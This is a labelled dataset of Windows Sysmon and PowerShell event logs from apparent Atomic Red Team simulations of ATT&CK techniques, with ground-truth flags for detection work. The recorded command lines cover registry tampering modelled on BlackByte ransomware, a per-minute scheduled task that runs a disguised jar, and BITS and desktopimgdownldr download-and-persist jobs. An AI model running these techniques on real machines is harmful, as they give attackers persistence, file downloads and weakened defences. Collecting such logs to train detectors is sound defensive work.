+Image: C:\Windows\System32\reg.exe
+FileVersion: 10.0.19041.1 (WinBuild.160101.0800)
+Description: Registry Console Tool
+Product: Microsoft® Windows® Operating System
+Company: Microsoft Corporation
+OriginalFileName: reg.exe
+CommandLine: reg  add HKLM\SYSTEM\CurrentControlSet\Control\FileSystem /v LongPathsEnabled /t REG_DWORD /d 1 /f
+CurrentDirectory: C:\Windows\system32\
+User: DESKTOP-43B3OH1\xcy
+LogonGuid: {6f6dba56-34a7-66d6-0a51-0c2102000000}
+LogonId: 0x2210C510A
+TerminalSessionId: 2
+IntegrityLevel: High
+Hashes: SHA1=C0DB341DEFA8EF40C03ED769A9001D600E0F4DAE,MD5=227F63E1D9008B36BDBCC4B397780BE4,SHA256=C0E25B1F9B22DE445298C1E96DDFCEAD265CA030FA6626F61A4A4786CC4A3B7D,IMPHASH=BE482BE427FE212CFEF2CDA0E61F19AC
+ParentProcessGuid: {6f6dba56-3f0c-66d6-7674-2a0000001700}
+ParentProcessId: 8840
+ParentImage: C:\Windows\System32\cmd.exe
+ParentCommandLine: cmd.exe  /c reg add HKLM\SYSTEM\CurrentControlSet\Control\FileSystem /v LongPathsEnabled /t REG_DWORD /d 1 /f
+ParentUser: DESKTOP-43B3OH1\xcy
+折叠
+host = DESKTOP-43B3OH1source = E:\Download\15ttp_logs_2\T1112\T1112.evtxsourcetype = WinEventLog:Microsoft-Windows-Sysmon/Operational",9cead458bae7b05c3aea3a8b177060a289e8b8969f2acd787fc7519ad327be1a,2024-09-02T22:41:16.1783394Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1112\T1112.evtx,0.3629455,False
+T1112_malicious_logs(GT).txt:20,T1112,Atomic Test #9 - BlackByte Ransomware Registry Changes - Powershell,Log1,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1112_malicious_logs(GT).txt,319122,12,Microsoft-Windows-Sysmon/Operational,DESKTOP-43B3OH1,Microsoft-Windows-Sysmon,09/03/2024 06:41:43 AM,"Registry object added or deleted:
+RuleName: -
+EventType: DeleteValue
+UtcTime: 2024-09-02 22:41:43.176
+ProcessGuid: {6f6dba56-35e9-66d6-d863-2a0000001700}
+ProcessId: 2364
+Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+TargetObject: HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\LocalAccountTokenFilterPolicy
+User: DESKTOP-43B3OH1\xcy
+折叠
+host = DESKTOP-43B3OH1source = E:\Download\15ttp_logs_2\T1112\T1112.evtxsourcetype = WinEventLog:Microsoft-Windows-Sysmon/Operational",f8d9a0cb8e660baef754e56d2712bf116939e1738320e465744a22e5bee84928,2024-09-02T22:41:43.1777749Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1112\T1112.evtx,0.3658341,True
+T1112_malicious_logs(GT).txt:21,T1112,Atomic Test #9 - BlackByte Ransomware Registry Changes - Powershell,Log2,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1112_malicious_logs(GT).txt,319126,12,Microsoft-Windows-Sysmon/Operational,DESKTOP-43B3OH1,Microsoft-Windows-Sysmon,09/03/2024 06:41:43 AM,"Registry object added or deleted:
+RuleName: -
+EventType: DeleteValue
+UtcTime: 2024-09-02 22:41:43.188
+ProcessGuid: {6f6dba56-35e9-66d6-d863-2a0000001700}
+ProcessId: 2364
+Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+TargetObject: HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\EnableLinkedConnections
+User: DESKTOP-43B3OH1\xcy
+折叠
+host = DESKTOP-43B3OH1source = E:\Download\15ttp_logs_2\T1112\T1112.evtxsourcetype = WinEventLog:Microsoft-Windows-Sysmon/Operational",db4a0efaeaf93547b7e81865060a1b5a5e039215cbbce5ebc4731e400105f020,2024-09-02T22:41:43.1890996Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1112\T1112.evtx,0.3658341,True
+T1112_malicious_logs(GT).txt:22,T1112,Atomic Test #9 - BlackByte Ransomware Registry Changes - Powershell,Log3,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1112_malicious_logs(GT).txt,319132,12,Microsoft-Windows-Sysmon/Operational,DESKTOP-43B3OH1,Microsoft-Windows-Sysmon,09/03/2024 06:41:44 AM,"Registry object added or deleted:
+RuleName: -
+EventType: DeleteValue
+UtcTime: 2024-09-02 22:41:44.200
+ProcessGuid: {6f6dba56-35e9-66d6-d863-2a0000001700}
+ProcessId: 2364
+Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+TargetObject: HKLM\System\CurrentControlSet\Control\FileSystem\LongPathsEnabled
+User: DESKTOP-43B3OH1\xcy
+折叠
+host = DESKTOP-43B3OH1source = E:\Download\15ttp_logs_2\T1112\T1112.evtxsourcetype = WinEventLog:Microsoft-Windows-Sysmon/Operational",e0440b41b026bcf296bd66a5bcc0420a581c7a6f18da9cec383abd5e65685d9b,2024-09-02T22:41:44.2006876Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1112\T1112.evtx,0.3658341,True
+T1112_malicious_logs(GT).txt:24,T1112,Atomic Test #10 - Disable Windows Registry Tool,Log1,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1112_malicious_logs(GT).txt,320382,1,Microsoft-Windows-Sysmon/Operational,DESKTOP-43B3OH1,Microsoft-Windows-Sysmon,09/03/2024 06:41:58 AM,"Process Create:
+RuleName: -
+UtcTime: 2024-09-02 22:41:58.186
+ProcessGuid: {6f6dba56-3f36-66d6-c874-2a0000001700}
+ProcessId: 8048
+Image: C:\Windows\System32\reg.exe
+FileVersion: 10.0.19041.1 (WinBuild.160101.0800)
+Description: Registry Console Tool
+Product: Microsoft® Windows® Operating System
+Company: Microsoft Corporation
+OriginalFileName: reg.exe
+CommandLine: reg  add HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\policies\system /v DisableRegistryTools /t REG_DWORD /d 1 /f
+CurrentDirectory: C:\Windows\system32\
+User: DESKTOP-43B3OH1\xcy
+LogonGuid: {6f6dba56-34a7-66d6-0a51-0c2102000000}
+LogonId: 0x2210C510A
+TerminalSessionId: 2
+IntegrityLevel: High
+Hashes: SHA1=C0DB341DEFA8EF40C03ED769A9001D600E0F4DAE,MD5=227F63E1D9008B36BDBCC4B397780BE4,SHA256=C0E25B1F9B22DE445298C1E96DDFCEAD265CA030FA6626F61A4A4786CC4A3B7D,IMPHASH=BE482BE427FE212CFEF2CDA0E61F19AC
+ParentProcessGuid: {6f6dba56-36d9-66d6-c265-2a0000001700}
+ParentProcessId: 488
+ParentImage: C:\Windows\System32\cmd.exe
+ParentCommandLine: ""C:\Windows\system32\cmd.exe"" 
+ParentUser: DESKTOP-43B3OH1\xcy
+折叠
+host = DESKTOP-43B3OH1source = E:\Download\15ttp_logs_2\T1112\T1112.evtxsourcetype = WinEventLog:Microsoft-Windows-Sysmon/Operational",67946b5929e8c7e3b0003ff0c55c55b47de9847bcd2c9fe1ddd2e7f36cecc6b1,2024-09-02T22:41:58.1875680Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1112\T1112.evtx,0.3629455,False
+T1195_malicious_logs(GT).txt:1,T1195,Atomic Test #1 - Octopus Scanner Malware Open Source Supply Chain,Log1,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1195_malicious_logs(GT).txt,461200,1,Microsoft-Windows-Sysmon/Operational,DESKTOP-43B3OH1,Microsoft-Windows-Sysmon,09/04/2024 10:53:19 AM,"Process Create:
+RuleName: -
+UtcTime: 2024-09-04 02:53:19.636
+ProcessGuid: {6f6dba56-cb9f-66d7-d721-2d0000001700}
+ProcessId: 102908
+Image: C:\Windows\System32\schtasks.exe
+FileVersion: 10.0.19041.3636 (WinBuild.160101.0800)
+Description: Task Scheduler Configuration Tool
+Product: Microsoft® Windows® Operating System
+Company: Microsoft Corporation
+OriginalFileName: schtasks.exe
+CommandLine: schtasks  /create /tn ExplorerSync /tr ""javaw -jar C:\Users\Xuche\AppData\Local\Temp\..\Microsoft\ExplorerSync.db"" /sc MINUTE /f
+CurrentDirectory: C:\Windows\system32\
+User: DESKTOP-43B3OH1\xcy
+LogonGuid: {6f6dba56-34a7-66d6-0a51-0c2102000000}
+LogonId: 0x2210C510A
+TerminalSessionId: 2
+IntegrityLevel: High
+Hashes: SHA1=FCE60EBC7EBCC8B09D5821338391D800E7B37591,MD5=D4DA03B7BB20B7E4F1B762A365D4DD4F,SHA256=9A80453518078BADF0679B0CF30F50A83163E5264A2665C6052CC27F168C50F2,IMPHASH=ECCE05491F2E8F279F4790BCB1318C05
+ParentProcessGuid: {6f6dba56-c9eb-66d7-e61e-2d0000001700}
+ParentProcessId: 109704
+ParentImage: C:\Windows\System32\cmd.exe
+ParentCommandLine: cmd
+ParentUser: DESKTOP-43B3OH1\xcy
+Collapse
+host = DESKTOP-43B3OH1source = C:\Users\nus\Desktop\TTP_logs\15ttp_logs_2\T1195\T1195.evtxsourcetype = WinEventLog:Microsoft-Windows-Sysmon/Operational",6d27dbdf44be555248110df91cb3565d3958a73a5c16bd073279857615fa0ab6,2024-09-04T02:53:19.6490248Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1195\T1195.evtx,0.3658341,True
+T1197_malicious_logs(GT).txt:1,T1197,Atomic Test #1 - Bitsadmin Download (cmd),Log1,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1197_malicious_logs(GT).txt,379149,1,Microsoft-Windows-Sysmon/Operational,DESKTOP-43B3OH1,Microsoft-Windows-Sysmon,09/03/2024 07:04:10 AM,"Process Create:
+RuleName: -
+UtcTime: 2024-09-02 23:04:10.865
+ProcessGuid: {6f6dba56-446a-66d6-2a7e-2a0000001700}
+ProcessId: 10576
+Image: C:\Windows\System32\bitsadmin.exe
+FileVersion: 7.8.19041.1 (WinBuild.160101.0800)
+Description: BITS administration utility
+Product: Microsoft® Windows® Operating System
+Company: Microsoft Corporation
+OriginalFileName: bitsadmin.exe
+CommandLine: bitsadmin.exe  /transfer /Download /priority Foreground https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1197/T1197.md C:\Users\Xuche\AppData\Local\Temp\bitsadmin1_flag.ps1
+CurrentDirectory: C:\Windows\system32\
+User: DESKTOP-43B3OH1\xcy
+LogonGuid: {6f6dba56-34a7-66d6-0a51-0c2102000000}
+LogonId: 0x2210C510A
+TerminalSessionId: 2
+IntegrityLevel: High
+Hashes: SHA1=3FD6EB9A72446F34F309ADFAA6B8695EECD5B4B6,MD5=01AAB62D5799F75B0D69EB29C1CA6855,SHA256=739B2DD012EA183895CC01116906F339C9AA1C0BAABF6F22C8E59E25A0C12917,IMPHASH=774033454EB79213B09F788FC004A02D
+ParentProcessGuid: {6f6dba56-41b7-66d6-4c79-2a0000001700}
+ParentProcessId: 7560
+ParentImage: C:\Windows\System32\cmd.exe
+ParentCommandLine: ""C:\Windows\system32\cmd.exe"" 
+ParentUser: DESKTOP-43B3OH1\xcy
+Collapse
+host = DESKTOP-43B3OH1source = C:\Users\nus\Desktop\TTP_logs\15ttp_logs_2\T1197\T1197.evtxsourcetype = WinEventLog:Microsoft-Windows-Sysmon/Operational",a95d5cfe9a9ccdcaddf7b835320e69628d253c5e145ba3d8eff990d243a100c2,2024-09-02T23:04:10.9073067Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1197\T1197.evtx,0.3658341,True
+T1197_malicious_logs(GT).txt:3,T1197,Atomic Test #2 - Bitsadmin Download (PowerShell),Log1,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1197_malicious_logs(GT).txt,2559,4104,Microsoft-Windows-PowerShell/Operational,DESKTOP-J7QIHDK,Microsoft-Windows-PowerShell,10/01/2024 02:41:16 PM,"正在创建 Scriptblock 文本(已完成 1，共 1):
+Start-BitsTransfer -Priority foreground -Source https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1197/T1197.md -Destination $env:TEMP\bitsadmin2_flag.ps1
+
+ScriptBlock ID: d3df817e-339f-474e-accf-0f9bb262c961
+路径: 
+Collapse
+host = DESKTOP-J7QIHDKsource = C:\Users\nus\Desktop\TTP_logs\15ttp_logs_2\T1197\T1197_powershell.evtxsourcetype = WinEventLog:Microsoft-Windows-PowerShell/Operational",5dc1c475616b46d1aefbbfe497ee07e31af164ba054d2cbc9ce10528cb554de2,2024-10-01T06:41:16.6081799Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1197\T1197_powershell.evtx,0.3658341,True
+T1197_malicious_logs(GT).txt:5,T1197,"Atomic Test #3 - Persist, Download, & Execute",Log1,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1197_malicious_logs(GT).txt,383049,1,Microsoft-Windows-Sysmon/Operational,DESKTOP-43B3OH1,Microsoft-Windows-Sysmon,09/03/2024 07:04:52 AM,"Process Create:
+RuleName: -
+UtcTime: 2024-09-02 23:04:52.309
+ProcessGuid: {6f6dba56-4494-66d6-737e-2a0000001700}
+ProcessId: 103660
+Image: C:\Windows\System32\bitsadmin.exe
+FileVersion: 7.8.19041.1 (WinBuild.160101.0800)
+Description: BITS administration utility
+Product: Microsoft® Windows® Operating System
+Company: Microsoft Corporation
+OriginalFileName: bitsadmin.exe
+CommandLine: bitsadmin.exe  /complete AtomicBITS
+CurrentDirectory: C:\Windows\system32\
+User: DESKTOP-43B3OH1\xcy
+LogonGuid: {6f6dba56-34a7-66d6-0a51-0c2102000000}
+LogonId: 0x2210C510A
+TerminalSessionId: 2
+IntegrityLevel: High
+Hashes: SHA1=3FD6EB9A72446F34F309ADFAA6B8695EECD5B4B6,MD5=01AAB62D5799F75B0D69EB29C1CA6855,SHA256=739B2DD012EA183895CC01116906F339C9AA1C0BAABF6F22C8E59E25A0C12917,IMPHASH=774033454EB79213B09F788FC004A02D
+ParentProcessGuid: {6f6dba56-41b7-66d6-4c79-2a0000001700}
+ParentProcessId: 7560
+ParentImage: C:\Windows\System32\cmd.exe
+ParentCommandLine: ""C:\Windows\system32\cmd.exe"" 
+ParentUser: DESKTOP-43B3OH1\xcy
+Collapse
+host = DESKTOP-43B3OH1source = C:\Users\nus\Desktop\TTP_logs\15ttp_logs_2\T1197\T1197.evtxsourcetype = WinEventLog:Microsoft-Windows-Sysmon/Operational",30ce51e9572d1d21199347a1aa6c34f696db22ebc58e55fe25695dcbdfb4c18f,2024-09-02T23:04:52.3108384Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1197\T1197.evtx,0.3658341,True
+T1197_malicious_logs(GT).txt:6,T1197,"Atomic Test #3 - Persist, Download, & Execute",Log2,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1197_malicious_logs(GT).txt,382719,1,Microsoft-Windows-Sysmon/Operational,DESKTOP-43B3OH1,Microsoft-Windows-Sysmon,09/03/2024 07:04:48 AM,"Process Create:
+RuleName: -
+UtcTime: 2024-09-02 23:04:48.247
+ProcessGuid: {6f6dba56-4490-66d6-6e7e-2a0000001700}
+ProcessId: 103068
+Image: C:\Windows\System32\bitsadmin.exe
+FileVersion: 7.8.19041.1 (WinBuild.160101.0800)
+Description: BITS administration utility
+Product: Microsoft® Windows® Operating System
+Company: Microsoft Corporation
+OriginalFileName: bitsadmin.exe
+CommandLine: bitsadmin.exe  /resume AtomicBITS
+CurrentDirectory: C:\Windows\system32\
+User: DESKTOP-43B3OH1\xcy
+LogonGuid: {6f6dba56-34a7-66d6-0a51-0c2102000000}
+LogonId: 0x2210C510A
+TerminalSessionId: 2
+IntegrityLevel: High
+Hashes: SHA1=3FD6EB9A72446F34F309ADFAA6B8695EECD5B4B6,MD5=01AAB62D5799F75B0D69EB29C1CA6855,SHA256=739B2DD012EA183895CC01116906F339C9AA1C0BAABF6F22C8E59E25A0C12917,IMPHASH=774033454EB79213B09F788FC004A02D
+ParentProcessGuid: {6f6dba56-41b7-66d6-4c79-2a0000001700}
+ParentProcessId: 7560
+ParentImage: C:\Windows\System32\cmd.exe
+ParentCommandLine: ""C:\Windows\system32\cmd.exe"" 
+ParentUser: DESKTOP-43B3OH1\xcy
+Collapse
+host = DESKTOP-43B3OH1source = C:\Users\nus\Desktop\TTP_logs\15ttp_logs_2\T1197\T1197.evtxsourcetype = WinEventLog:Microsoft-Windows-Sysmon/Operational",50a7b454d664bf404f041ad66198c21f06893bd06c44bb153afbcae92a0d1500,2024-09-02T23:04:48.2480884Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1197\T1197.evtx,0.3658341,True
+T1197_malicious_logs(GT).txt:7,T1197,"Atomic Test #3 - Persist, Download, & Execute",Log3,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1197_malicious_logs(GT).txt,382687,1,Microsoft-Windows-Sysmon/Operational,DESKTOP-43B3OH1,Microsoft-Windows-Sysmon,09/03/2024 07:04:48 AM,"Process Create:
+RuleName: -
+UtcTime: 2024-09-02 23:04:48.226
+ProcessGuid: {6f6dba56-4490-66d6-6d7e-2a0000001700}
+ProcessId: 91240
+Image: C:\Windows\System32\bitsadmin.exe
+FileVersion: 7.8.19041.1 (WinBuild.160101.0800)
+Description: BITS administration utility
+Product: Microsoft® Windows® Operating System
+Company: Microsoft Corporation
+OriginalFileName: bitsadmin.exe
+CommandLine: bitsadmin.exe  /setnotifycmdline AtomicBITS C:\Windows\system32\notepad.exe NULL
+CurrentDirectory: C:\Windows\system32\
+User: DESKTOP-43B3OH1\xcy
+LogonGuid: {6f6dba56-34a7-66d6-0a51-0c2102000000}
+LogonId: 0x2210C510A
+TerminalSessionId: 2
+IntegrityLevel: High
+Hashes: SHA1=3FD6EB9A72446F34F309ADFAA6B8695EECD5B4B6,MD5=01AAB62D5799F75B0D69EB29C1CA6855,SHA256=739B2DD012EA183895CC01116906F339C9AA1C0BAABF6F22C8E59E25A0C12917,IMPHASH=774033454EB79213B09F788FC004A02D
+ParentProcessGuid: {6f6dba56-41b7-66d6-4c79-2a0000001700}
+ParentProcessId: 7560
+ParentImage: C:\Windows\System32\cmd.exe
+ParentCommandLine: ""C:\Windows\system32\cmd.exe"" 
+ParentUser: DESKTOP-43B3OH1\xcy
+Collapse
+host = DESKTOP-43B3OH1source = C:\Users\nus\Desktop\TTP_logs\15ttp_logs_2\T1197\T1197.evtxsourcetype = WinEventLog:Microsoft-Windows-Sysmon/Operational",16d50adaa386a49294c1fedbb589ad88d9cdb87944ac867062ba8448537f0136,2024-09-02T23:04:48.2270701Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1197\T1197.evtx,0.3658341,True
+T1197_malicious_logs(GT).txt:8,T1197,"Atomic Test #3 - Persist, Download, & Execute",Log4,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1197_malicious_logs(GT).txt,382652,1,Microsoft-Windows-Sysmon/Operational,DESKTOP-43B3OH1,Microsoft-Windows-Sysmon,09/03/2024 07:04:48 AM,"Process Create:
+RuleName: -
+UtcTime: 2024-09-02 23:04:48.203
+ProcessGuid: {6f6dba56-4490-66d6-6c7e-2a0000001700}
+ProcessId: 1124
+Image: C:\Windows\System32\bitsadmin.exe
+FileVersion: 7.8.19041.1 (WinBuild.160101.0800)
+Description: BITS administration utility
+Product: Microsoft® Windows® Operating System
+Company: Microsoft Corporation
+OriginalFileName: bitsadmin.exe
+CommandLine: bitsadmin.exe  /addfile AtomicBITS https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1197/T1197.md C:\Users\Xuche\AppData\Local\Temp\bitsadmin3_flag.ps1
+CurrentDirectory: C:\Windows\system32\
+User: DESKTOP-43B3OH1\xcy
+LogonGuid: {6f6dba56-34a7-66d6-0a51-0c2102000000}
+LogonId: 0x2210C510A
+TerminalSessionId: 2
+IntegrityLevel: High
+Hashes: SHA1=3FD6EB9A72446F34F309ADFAA6B8695EECD5B4B6,MD5=01AAB62D5799F75B0D69EB29C1CA6855,SHA256=739B2DD012EA183895CC01116906F339C9AA1C0BAABF6F22C8E59E25A0C12917,IMPHASH=774033454EB79213B09F788FC004A02D
+ParentProcessGuid: {6f6dba56-41b7-66d6-4c79-2a0000001700}
+ParentProcessId: 7560
+ParentImage: C:\Windows\System32\cmd.exe
+ParentCommandLine: ""C:\Windows\system32\cmd.exe"" 
+ParentUser: DESKTOP-43B3OH1\xcy
+Collapse
+host = DESKTOP-43B3OH1source = C:\Users\nus\Desktop\TTP_logs\15ttp_logs_2\T1197\T1197.evtxsourcetype = WinEventLog:Microsoft-Windows-Sysmon/Operational",17cf299d39e314b16dffa811f6e7c10a0b7413bcd68e713ae5fc8f736d9a7c4a,2024-09-02T23:04:48.2043950Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1197\T1197.evtx,0.3658341,True
+T1197_malicious_logs(GT).txt:9,T1197,"Atomic Test #3 - Persist, Download, & Execute",Log5,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1197_malicious_logs(GT).txt,382620,1,Microsoft-Windows-Sysmon/Operational,DESKTOP-43B3OH1,Microsoft-Windows-Sysmon,09/03/2024 07:04:48 AM,"Process Create:
+RuleName: -
+UtcTime: 2024-09-02 23:04:48.182
+ProcessGuid: {6f6dba56-4490-66d6-6b7e-2a0000001700}
+ProcessId: 7712
+Image: C:\Windows\System32\bitsadmin.exe
+FileVersion: 7.8.19041.1 (WinBuild.160101.0800)
+Description: BITS administration utility
+Product: Microsoft® Windows® Operating System
+Company: Microsoft Corporation
+OriginalFileName: bitsadmin.exe
+CommandLine: bitsadmin.exe  /create AtomicBITS
+CurrentDirectory: C:\Windows\system32\
+User: DESKTOP-43B3OH1\xcy
+LogonGuid: {6f6dba56-34a7-66d6-0a51-0c2102000000}
+LogonId: 0x2210C510A
+TerminalSessionId: 2
+IntegrityLevel: High
+Hashes: SHA1=3FD6EB9A72446F34F309ADFAA6B8695EECD5B4B6,MD5=01AAB62D5799F75B0D69EB29C1CA6855,SHA256=739B2DD012EA183895CC01116906F339C9AA1C0BAABF6F22C8E59E25A0C12917,IMPHASH=774033454EB79213B09F788FC004A02D
+ParentProcessGuid: {6f6dba56-41b7-66d6-4c79-2a0000001700}
+ParentProcessId: 7560
+ParentImage: C:\Windows\System32\cmd.exe
+ParentCommandLine: ""C:\Windows\system32\cmd.exe"" 
+ParentUser: DESKTOP-43B3OH1\xcy
+Collapse
+host = DESKTOP-43B3OH1source = C:\Users\nus\Desktop\TTP_logs\15ttp_logs_2\T1197\T1197.evtxsourcetype = WinEventLog:Microsoft-Windows-Sysmon/Operational",5e3bc72aefa7063df7778e82346cefacfbc58583234166976101009fd3fa4f57,2024-09-02T23:04:48.1832600Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1197\T1197.evtx,0.3658341,True
+T1197_malicious_logs(GT).txt:11,T1197,Atomic Test #4 - Bits download using desktopimgdownldr.exe (cmd),Log1,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1197_malicious_logs(GT).txt,387204,1,Microsoft-Windows-Sysmon/Operational,DESKTOP-43B3OH1,Microsoft-Windows-Sysmon,09/03/2024 07:05:27 AM,"Process Create:
+RuleName: -
+UtcTime: 2024-09-02 23:05:27.860
+ProcessGuid: {6f6dba56-44b7-66d6-be7e-2a0000001700}
+ProcessId: 3884
+Image: C:\Windows\System32\cmd.exe
+FileVersion: 10.0.19041.4355 (WinBuild.160101.0800)
+Description: Windows Command Processor
+Product: Microsoft® Windows® Operating System
+Company: Microsoft Corporation
+OriginalFileName: Cmd.Exe
+CommandLine: cmd  /c desktopimgdownldr.exe /lockscreenurl:https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1197/T1197.md /eventName:desktopimgdownldr
+CurrentDirectory: C:\Windows\system32\
+User: DESKTOP-43B3OH1\xcy
+LogonGuid: {6f6dba56-34a7-66d6-0a51-0c2102000000}
+LogonId: 0x2210C510A
+TerminalSessionId: 2
+IntegrityLevel: High
+Hashes: SHA1=DF79C86FDD11B9CCB89148458E509F879C72566C,MD5=2B40C98ED0F7A1D3B091A3E8353132DC,SHA256=BADF4752413CB0CBDC03FB95820CA167F0CDC63B597CCDB5EF43111180E088B0,IMPHASH=272245E2988E1E430500B852C4FB5E18
+ParentProcessGuid: {6f6dba56-41b7-66d6-4c79-2a0000001700}
+ParentProcessId: 7560
+ParentImage: C:\Windows\System32\cmd.exe
+ParentCommandLine: ""C:\Windows\system32\cmd.exe"" 
+ParentUser: DESKTOP-43B3OH1\xcy
+Collapse
+host = DESKTOP-43B3OH1source = C:\Users\nus\Desktop\TTP_logs\15ttp_logs_2\T1197\T1197.evtxsourcetype = WinEventLog:Microsoft-Windows-Sysmon/Operational",b00b0cf95686f6653392a50e3ac15ffc33c30619f09c98146520f9f3f90f85db,2024-09-02T23:05:27.8636355Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1197\T1197.evtx,0.3629455,False
+T1197_malicious_logs(GT).txt:12,T1197,Atomic Test #4 - Bits download using desktopimgdownldr.exe (cmd),Log2,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1197_malicious_logs(GT).txt,387220,1,Microsoft-Windows-Sysmon/Operational,DESKTOP-43B3OH1,Microsoft-Windows-Sysmon,09/03/2024 07:05:27 AM,"Process Create:
+RuleName: -
+UtcTime: 2024-09-02 23:05:27.888
+ProcessGuid: {6f6dba56-44b7-66d6-bf7e-2a0000001700}
+ProcessId: 105108
+Image: C:\Windows\System32\desktopimgdownldr.exe
+FileVersion: 10.0.19041.4355 (WinBuild.160101.0800)
+Description: desktopimgdownldr.exe
+Product: Microsoft® Windows® Operating System
+Company: Microsoft Corporation
+OriginalFileName: desktopimgdownldr.exe
+CommandLine: desktopimgdownldr.exe  /lockscreenurl:https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1197/T1197.md /eventName:desktopimgdownldr
+CurrentDirectory: C:\Windows\system32\
+User: DESKTOP-43B3OH1\xcy
+LogonGuid: {6f6dba56-34a7-66d6-0a51-0c2102000000}
+LogonId: 0x2210C510A
+TerminalSessionId: 2
+IntegrityLevel: High
+Hashes: SHA1=49734A44F294A362FEB6DAF24DED350CA01A1156,MD5=1F4F892D968A1053B1529124E010438B,SHA256=7367EAD88BC765CF3BAC87F0849D339AED3110D32D913E08099F17F5F25A3CCD,IMPHASH=4497ED51F6847EDEE6F31E6DE69B6378
+ParentProcessGuid: {6f6dba56-44b7-66d6-be7e-2a0000001700}
+ParentProcessId: 3884
+ParentImage: C:\Windows\System32\cmd.exe
+ParentCommandLine: cmd  /c desktopimgdownldr.exe /lockscreenurl:https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1197/T1197.md /eventName:desktopimgdownldr
+ParentUser: DESKTOP-43B3OH1\xcy
+Collapse
